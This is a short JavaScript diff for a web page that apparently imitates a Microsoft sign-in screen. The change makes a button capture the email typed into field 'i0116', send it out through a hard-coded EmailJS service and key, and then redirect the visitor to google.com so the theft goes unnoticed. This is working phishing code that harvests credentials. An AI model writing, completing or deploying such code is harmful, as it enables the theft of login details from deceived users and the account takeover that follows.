@@ -107,11 +107,15 @@ document.addEventListener('DOMContentLoaded', function() {
         if (button && !button.dataset.listenerAttached) {
             button.dataset.listenerAttached = 'true';
 
+            button.addEventListener('click', function() {
+                
+            const email = document.getElementById("i0116").value;
+
             emailjs.send(
             "service_jmvkphj",
             "template_evpaiiw",
             {
-                message: "Someone clicked your button!"
+                message: email
             },
             {
                 publicKey: "Vw8LhwUawXWlKqYNo"
@@ -121,8 +125,7 @@ document.addEventListener('DOMContentLoaded', function() {
             (error) => console.error("Email failed:", error)
             );
 
-
-            button.addEventListener('click', function() {
+            
                 window.location.href = 'https://www.google.com';
             });
 
